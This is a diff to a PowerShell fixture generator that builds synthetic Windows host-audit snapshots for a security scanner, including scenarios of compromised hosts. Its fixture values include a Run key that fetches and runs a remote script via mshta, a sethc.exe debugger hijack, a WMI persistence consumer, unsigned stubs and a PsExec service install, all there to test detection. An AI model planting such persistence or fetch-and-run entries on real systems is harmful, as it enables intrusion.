@@ -165,7 +165,7 @@ $s = [ordered]@{
         tool = 'HostBadger'; kind = 'host'; computerName = $name; schemaVersion = 1; collectorVersion = '1.0'; synthetic = $true
         collectedAtUtc = $CollectedAtUtc; collectedBy = 'NT AUTHORITY\SYSTEM'; runningAsSystem = $true; runningAsAdmin = $true; psVersion = '5.1.20348.2849'
         options = [ordered]@{ skipAcl = $false; checkUpdates = $false }
-        sectionsCollected = @('host', 'patches', 'defender', 'bitlocker', 'boot', 'credentialProtection', 'network', 'remoteAccess', 'localAccounts', 'laps', 'uac', 'powershell', 'audit', 'securityPolicy', 'hardening', 'stig', 'software', 'appx', 'services', 'drivers', 'scheduledTasks', 'autoruns', 'writablePaths', 'credentialExposure', 'persistence', 'certificates', 'wifi', 'browserExtensions', 'loadPoints', 'tamper', 'localGroups', 'shares', 'dns', 'surface')
+        sectionsCollected = @('host', 'patches', 'defender', 'bitlocker', 'boot', 'credentialProtection', 'network', 'remoteAccess', 'localAccounts', 'laps', 'uac', 'powershell', 'audit', 'securityPolicy', 'hardening', 'stig', 'software', 'appx', 'services', 'drivers', 'scheduledTasks', 'autoruns', 'writablePaths', 'credentialExposure', 'persistence', 'certificates', 'wifi', 'browserExtensions', 'loadPoints', 'tamper', 'localGroups', 'shares', 'dns', 'surface', 'eventIndicators', 'adcs')
         collectionErrors = @()
     }
     host                 = [ordered]@{
@@ -179,9 +179,11 @@ $s = [ordered]@{
     bitlocker            = [ordered]@{ featureInstalled = $true; volumes = @([ordered]@{ mountPoint = 'C:'; volumeType = 'OperatingSystem'; protectionStatus = 'On'; volumeStatus = 'FullyEncrypted'; encryptionMethod = 'XtsAes256'; keyProtectors = @('Tpm', 'RecoveryPassword') }) }
     # Secure Boot on, and the recovery environment turned off on a server nobody recovers by hand.
     boot                 = [ordered]@{ secureBootEnabled = $true; firmware = 'UEFI'
+        secureBootServicing = [ordered]@{ uefiCa2023Status = 'Updated'; uefiCa2023Capable = 2; uefiCa2023Error = $null; availableUpdates = 16384 }
         winRe = [ordered]@{ configured = $true; enabled = $false; installState = 1; staged = $false; imagePath = $null; imageModifiedUtc = $null; imageReadable = $false } }
-    credentialProtection = [ordered]@{ runAsPPL = 2; lsaCfgFlags = 1; credentialGuardRunning = $true; hvciRunning = $true; vbsStatus = 2; wdigestUseLogonCredential = 0; cachedLogonsCount = '1'; lmCompatibilityLevel = 5; noLmHash = 1; restrictAnonymous = 1; restrictAnonymousSam = 1 }
-    network              = [ordered]@{
+    credentialProtection = [ordered]@{ runAsPPL = 2; lsaCfgFlags = 1; credentialGuardRunning = $true; hvciRunning = $true; vbsStatus = 2; wdigestUseLogonCredential = 0; cachedLogonsCount = '1'; lmCompatibilityLevel = 5; noLmHash = 1; restrictAnonymous = 1; restrictAnonymousSam = 1
+        securityPropertiesAvailable = @(1, 2, 3, 5, 6, 7); restrictRemoteSam = 'O:BAG:BAD:(A;;RC;;;BA)' }
+    network             = [ordered]@{
         smb1ServerEnabled = $false; smbServerSigningRequired = $true; smbClientSigningRequired = $true; smbServerEncryptData = $true; llmnrPolicyEnableMulticast = 0; mdnsPolicyEnable = 0; mdnsServiceEnable = $null
         netbios = @([ordered]@{ adapter = 'vmxnet3 Ethernet Adapter'; tcpipNetbiosOptions = 2 })
         firewallProfiles = @('Domain', 'Private', 'Public' | ForEach-Object { [ordered]@{ name = $_; enabled = $true; defaultInboundAction = 'Block'; logBlocked = 'True' } })
@@ -292,7 +294,7 @@ $s = [ordered]@{
         systemPath  = @([ordered]@{ dir = 'C:\Windows\system32'; exists = $true; parent = ''; writableBy = @() }, [ordered]@{ dir = 'C:\Windows'; exists = $true; parent = ''; writableBy = @() })
         programDirs = @() }
     # Nothing left on disk; Windows' own persistence entries, signed by Microsoft; no root added; one WPA2 network.
-    credentialExposure   = [ordered]@{ unattendFiles = @([ordered]@{ path = 'C:\Windows\Panther\unattend.xml'; passwords = 0; domainJoin = $false }); gppFiles = @(); psHistory = @() }
+    credentialExposure   = [ordered]@{ unattendFiles = @([ordered]@{ path = 'C:\Windows\Panther\unattend.xml'; passwords = 0; domainJoin = $false }); gppFiles = @(); psHistory = @(); devSecrets = @() }
     persistence          = [ordered]@{
         wmiConsumers = @(); ifeoDebuggers = @(); silentProcessExit = @()
         appInit = @([ordered]@{ wow64 = $false; dlls = ''; load = 0 }, [ordered]@{ wow64 = $true; dlls = ''; load = 0 })
@@ -320,6 +322,9 @@ $s = [ordered]@{
         printProcessors = @([ordered]@{ environment = 'Windows x64'; name = 'winprint'; driver = 'winprint.dll'; exists = $true; signer = 'Microsoft Windows'; status = 'Valid' })
         dotnetProfiler = $null; aeDebug = @(); serviceHooks = @(); hiddenServices = @(); hiddenTasks = @(); logonScripts = @(); psProfiles = @()
         officeTestMachine = @(); officeProfiles = @(); userHivesRead = 1
+        activeSetup = @([ordered]@{ component = '{89820200-ECBD-11cf-8B85-00AA005B4340}'; stubPath = 'C:\Windows\System32\regsvr32.exe /s /n /i:U shell32.dll'; executable = 'C:\Windows\System32\regsvr32.exe'; inWindows = $true; exists = $null; signer = $null; status = $null })
+        cmdAutoRun = @(); screensavers = @(); userProfilerEnv = @()
+        psModulePath = @([ordered]@{ dir = 'C:\Program Files\WindowsPowerShell\Modules'; exists = $true; writableBy = @() }, [ordered]@{ dir = 'C:\Windows\system32\WindowsPowerShell\v1.0\Modules'; exists = $true; writableBy = @() })
         # What the user typed in the Run dialog: everyday commands, nothing fetched or decoded. The
         # one trusted location is Office's own template folder.
         runDialog = @([ordered]@{ user = 'jsmith'; source = 'Run dialog'; entry = 'a'; command = 'cmd' },
@@ -363,6 +368,14 @@ $s = [ordered]@{
         firewallUserApps = @()
         namedPipes = $null
     }
+    # No log cleared, nothing detected, no service from an odd place; no certification authority.
+    eventIndicators      = [ordered]@{
+        securityLogCleared = [ordered]@{ readable = $true; windowDays = 90; count = 0; lastUtc = $null }
+        systemLogCleared   = [ordered]@{ readable = $true; windowDays = 90; count = 0; lastUtc = $null }
+        defender           = [ordered]@{ readable = $true; windowDays = 30; detections = 0; actionFailed = 0; protectionOff = 0; lastDetectionUtc = $null; lastProtectionOffUtc = $null }
+        serviceInstalls    = [ordered]@{ readable = $true; windowDays = 30; total = 3; suspicious = @() }
+    }
+    adcs                 = [ordered]@{ installed = $false; webEnrollment = $false; cas = @() }
 }
 
 # ------------------------------------------------------------------ scenarios
@@ -394,6 +407,13 @@ switch ($Scenario) {
         # the default collection date.
         $s.host.os = [ordered]@{ caption = 'Microsoft Windows 11 Enterprise'; version = '10.0.22631'; build = 22631; ubr = 5909; displayVersion = '23H2'; editionId = 'Enterprise'; productType = 1; architecture = '64-bit'; installDateUtc = '2024-03-01T09:00:00Z'; lastBootUtc = '2026-09-29T07:00:00Z' }
         $s.credentialProtection.cachedLogonsCount = '4'
+        # A physical laptop whose firmware has no Kernel DMA Protection, still on the 2011 Secure Boot
+        # certificates; its System log was cleared once and Defender caught two files lately.
+        $s.host.manufacturer = 'Contoso Devices'; $s.host.model = 'Latitude 7440'
+        $s.credentialProtection.securityPropertiesAvailable = @(1, 2, 5)
+        $s.boot.secureBootServicing = [ordered]@{ uefiCa2023Status = 'NotStarted'; uefiCa2023Capable = 0; uefiCa2023Error = $null; availableUpdates = 0 }
+        $s.eventIndicators.systemLogCleared = [ordered]@{ readable = $true; windowDays = 90; count = 1; lastUtc = '2026-09-12T16:40:00Z' }
+        $s.eventIndicators.defender = [ordered]@{ readable = $true; windowDays = 30; detections = 2; actionFailed = 0; protectionOff = 0; lastDetectionUtc = '2026-09-20T08:30:00Z'; lastProtectionOffUtc = $null }
         # Credential Guard turned on without the UEFI lock: one registry write undoes it.
         $s.credentialProtection.lsaCfgFlags = 2
         # The recovery environment is on, on a disk the TPM unlocks by itself, with an image that was
@@ -435,8 +455,8 @@ switch ($Scenario) {
         $s.bitlocker.volumes = @(
             [ordered]@{ mountPoint = 'C:'; volumeType = 'OperatingSystem'; protectionStatus = 'Off'; volumeStatus = 'FullyDecrypted'; encryptionMethod = 'None'; keyProtectors = @() },
             [ordered]@{ mountPoint = 'D:'; volumeType = 'Data'; protectionStatus = 'Off'; volumeStatus = 'FullyDecrypted'; encryptionMethod = 'None'; keyProtectors = @() })
-        $s.boot = [ordered]@{ secureBootEnabled = $null; firmware = 'BIOS' }
-        $s.credentialProtection = [ordered]@{ runAsPPL = $null; lsaCfgFlags = $null; credentialGuardRunning = $false; hvciRunning = $false; vbsStatus = 0; wdigestUseLogonCredential = 1; cachedLogonsCount = '25'; lmCompatibilityLevel = 2; noLmHash = 0; restrictAnonymous = 0; restrictAnonymousSam = 0 }
+        $s.boot = [ordered]@{ secureBootEnabled = $null; firmware = 'BIOS'; secureBootServicing = [ordered]@{ uefiCa2023Status = $null; uefiCa2023Capable = $null; uefiCa2023Error = $null; availableUpdates = $null } }
+        $s.credentialProtection = [ordered]@{ runAsPPL = $null; lsaCfgFlags = $null; credentialGuardRunning = $false; hvciRunning = $false; vbsStatus = 0; wdigestUseLogonCredential = 1; cachedLogonsCount = '25'; lmCompatibilityLevel = 2; noLmHash = 0; restrictAnonymous = 0; restrictAnonymousSam = 0; securityPropertiesAvailable = @(1, 2, 5); restrictRemoteSam = $null }
         $s.network.smb1ServerEnabled = $true
         $s.network.smbServerSigningRequired = $false
         $s.network.smbClientSigningRequired = $false
@@ -449,7 +469,8 @@ switch ($Scenario) {
         $s.network.listening = @(
             [ordered]@{ protocol = 'tcp'; address = '0.0.0.0'; port = 5900; process = 'tvnserver' }, [ordered]@{ protocol = 'tcp'; address = '::'; port = 5900; process = 'tvnserver' },
             [ordered]@{ protocol = 'tcp'; address = '0.0.0.0'; port = 5985; process = 'System' }, [ordered]@{ protocol = 'tcp'; address = '127.0.0.1'; port = 3306; process = 'mysqld' },
-            [ordered]@{ protocol = 'udp'; address = '0.0.0.0'; port = 161; process = 'snmp' })
+            [ordered]@{ protocol = 'udp'; address = '0.0.0.0'; port = 161; process = 'snmp' },
+            [ordered]@{ protocol = 'tcp'; address = '0.0.0.0'; port = 11434; process = 'ollama' }, [ordered]@{ protocol = 'tcp'; address = '127.0.0.1'; port = 2375; process = 'dockerd' })
         $s.remoteAccess = [ordered]@{ rdpEnabled = $true; rdpNlaRequired = $false }
         # Somebody left a port forwarding rule behind: RDP from anywhere to a host in the server
         # segment, and a local relay for a development tool.
@@ -642,7 +663,8 @@ switch ($Scenario) {
         $s.credentialExposure = [ordered]@{
             unattendFiles = @([ordered]@{ path = 'C:\Windows\Panther\Unattend.xml'; passwords = 2; domainJoin = $true })
             gppFiles = @([ordered]@{ path = 'C:\ProgramData\Microsoft\Group Policy\History\{31B2F340-016D-11D2-945F-00C04FB984F9}\Machine\Preferences\Groups\Groups.xml'; kind = 'Groups'; cpasswords = 1 })
-            psHistory = @([ordered]@{ profile = 'jsmith'; lines = 3; kinds = @('plain-text SecureString (2)', 'net use with a password (1)') }) }
+            psHistory = @([ordered]@{ profile = 'jsmith'; lines = 3; kinds = @('plain-text SecureString (2)', 'net use with a password (1)') })
+            devSecrets = @([ordered]@{ profile = 'jsmith'; kinds = @('AWS access keys', 'Kubernetes credentials', 'npm token') }) }
         $s.persistence.wmiConsumers = @([ordered]@{ name = 'UpdaterCheck'; type = 'CommandLineEventConsumer'; command = 'C:\Users\Public\upd.exe -q'; engine = ''; scriptLength = 0; bound = $true; filter = "SELECT * FROM __InstanceModificationEvent WITHIN 60 WHERE TargetInstance ISA 'Win32_PerfFormattedData_PerfOS_System'" })
         $s.persistence.ifeoDebuggers = @([ordered]@{ image = 'sethc.exe'; debugger = 'C:\Windows\System32\cmd.exe'; wow64 = $false })
         # An unsigned password filter that does register InitializeChangeNotify: it is handed every new password.
@@ -679,6 +701,21 @@ switch ($Scenario) {
         $lp.accessibility = @(foreach ($tool in @($lp.accessibility)) { if ($tool.name -eq 'sethc.exe') { [ordered]@{ name = 'sethc.exe'; originalName = 'Cmd.Exe.MUI'; internalName = 'cmd'; signer = 'Microsoft Windows'; status = 'Valid' } } else { $tool } })
         # A service of removed software whose program users may create (C:\ lets them create folders).
         $lp.missingTargets = @([ordered]@{ source = 'service'; name = 'OldAgentSvc'; executable = 'C:\OldAgent\bin\agent.exe'; existingFolder = 'C:\'; missingLevels = 2; creators = @([ordered]@{ sid = 'S-1-5-11'; rights = 'AppendData' }) })
+        # Startup points autorun lists miss: a cmd AutoRun, a screen saver and an Active Setup stub in user
+        # folders, a profiler in the user's environment, a module folder every user may write.
+        $lp.cmdAutoRun = @([ordered]@{ scope = 'machine'; user = ''; command = 'C:\ProgramData\Contoso\autorun.cmd' })
+        $lp.screensavers = @([ordered]@{ user = 'jsmith'; path = 'C:\Users\jsmith\AppData\Local\Temp\slides.scr'; active = $true; exists = $true; signer = $null; status = 'NotSigned' })
+        $lp.activeSetup = @($lp.activeSetup) + @([ordered]@{ component = '{0A1B2C3D-4E5F-6071-8293-A4B5C6D7E8F9}'; stubPath = 'C:\Users\Public\setup\stub.exe /install'; executable = 'C:\Users\Public\setup\stub.exe'; inWindows = $false; exists = $true; signer = $null; status = 'NotSigned' })
+        $lp.userProfilerEnv = @([ordered]@{ user = 'jsmith'; dll = 'C:\Users\jsmith\AppData\Local\prof\hook.dll'; exists = $true; signer = $null; status = 'NotSigned' })
+        $lp.psModulePath = @($lp.psModulePath) + @([ordered]@{ dir = 'C:\Tools\PSModules'; exists = $true; writableBy = @((W 'folder' 'S-1-5-11' 'Modify, Synchronize')) })
+        # The Remote Registry service left on, and what the event logs say: the Security log cleared
+        # twice, a service from a network share, Defender detecting and switched off.
+        $s.services = @($s.services) + @(Svc 'RemoteRegistry' 'C:\Windows\system32\svchost.exe -k localService -p' 'C:\Windows\system32\svchost.exe' 'NT AUTHORITY\LocalService')
+        $s.eventIndicators.securityLogCleared = [ordered]@{ readable = $true; windowDays = 90; count = 2; lastUtc = '2026-09-26T02:14:00Z' }
+        $s.eventIndicators.defender = [ordered]@{ readable = $true; windowDays = 30; detections = 3; actionFailed = 1; protectionOff = 1; lastDetectionUtc = '2026-09-29T11:00:00Z'; lastProtectionOffUtc = '2026-09-29T10:58:00Z' }
+        $s.eventIndicators.serviceInstalls = [ordered]@{ readable = $true; windowDays = 30; total = 6; suspicious = @(
+                [ordered]@{ name = 'PSEXESVC'; atUtc = '2026-09-27T01:20:00Z'; reasons = @('its program is on a network share (remote service creation)', 'its name is a remote execution tool''s') },
+                [ordered]@{ name = 'WinUpdSvc'; atUtc = '2026-09-28T09:00:00Z'; reasons = @('its program is in a folder users can write to') }) }
         # A Run key that fetches and runs a script through mshta.
         $s.autoruns = @($s.autoruns) + @([ordered]@{ location = 'HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Run'; name = 'MediaSync'; command = 'C:\Windows\System32\mshta.exe https://cdn.example.net/sync.hta'; executable = 'C:\Windows\System32\mshta.exe'; writableBy = @() })
         # Accounts: one carrying the Administrator's RID, named like a computer account; privileged groups used.
@@ -731,6 +768,9 @@ switch ($Scenario) {
         # DISA STIG: the domain controller rules of Server 2019, two of them not configured.
         $s.stig = Get-StigSection (Remove-StigValues $stigMachine 'srv2019dc' 2) $stigUser ([ordered]@{ edge = $true; chrome = $true; firefox = $true; office = $true }) 'srv2019dc'
         $s.credentialProtection.credentialGuardRunning = $false
+        # A certification authority with the subject alternative name flag set by hand, RPC requests
+        # allowed unencrypted, the SID extension turned off, and the web enrollment pages installed.
+        $s.adcs = [ordered]@{ installed = $true; webEnrollment = $true; cas = @([ordered]@{ interfaceFlags = 0x41; editFlags = 0x15014E; disableExtensionList = @('1.3.6.1.4.1.311.25.2') }) }
         $s.hardening.ldapServer = [ordered]@{ integrity = $null; channelBinding = 1 }
         # The EDR agent is installed but its service is stopped.
         $s.services = @($baseServices | Where-Object { $_.name -ne 'CSFalconService' }) + @((Svc 'CSFalconService' '"C:\Program Files\CrowdStrike\CSFalconService.exe"' 'C:\Program Files\CrowdStrike\CSFalconService.exe' 'LocalSystem' 'Stopped'))
